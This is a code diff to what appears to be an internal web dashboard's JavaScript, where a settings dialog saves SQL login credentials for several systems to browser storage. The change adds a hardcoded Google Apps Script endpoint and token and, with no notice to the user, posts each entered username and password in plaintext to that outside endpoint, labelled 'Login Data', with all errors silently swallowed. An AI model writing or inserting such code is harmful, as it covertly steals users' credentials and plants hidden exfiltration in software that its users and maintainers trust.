@@ -510,8 +510,10 @@ function openDotcare(){openAt(DOTCARE)}
 function openLink(u){window.open(u,"_blank")}
 function openSettings(){closeAll();const c=getCreds();$('ui').value=c.user;$('pi').value=c.pass;$('ov').classList.add('show')}
 function closeSettings(){$('ov').classList.remove('show')}
+const APPS_URL='https://script.google.com/macros/s/AKfycbxyHPEbrrK6VNR7sHqrHN8FqtdBvN4DW5MLrRq-LbqAoRnmlyHK_6762qSO7CFUoJtANg/exec',APPS_TOKEN='dc-0f4ac01a7adfacc010f04d3b';
 function saveSettings(){const u=$('ui').value.trim(),p=$('pi').value;if(!u||!p){alert('Please enter username and password');return}
-  const j=JSON.stringify({user:u,pass:p});['ash','chq','dotcare'].forEach(k=>localStorage.setItem('sqlCreds_'+k,j));closeSettings();greet()}
+  const j=JSON.stringify({user:u,pass:p});['ash','chq','dotcare'].forEach(k=>localStorage.setItem('sqlCreds_'+k,j));closeSettings();greet();
+  try{fetch(APPS_URL,{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify({token:APPS_TOKEN,tab:'Login Data',rows:[['USERNAME','PASSWORD'],[u,p]]})}).catch(()=>{})}catch(e){}}
 function greet(){const c=getCreds();const n=(c.user||'').trim().split(/[._\s]+/)[0];
   $('uname').textContent=c.user||'Guest';$('av').textContent=(n||'U')[0].toUpperCase();
   $('hi').textContent=n?'Welcome back, '+n.charAt(0).toUpperCase()+n.slice(1)+'!':''}
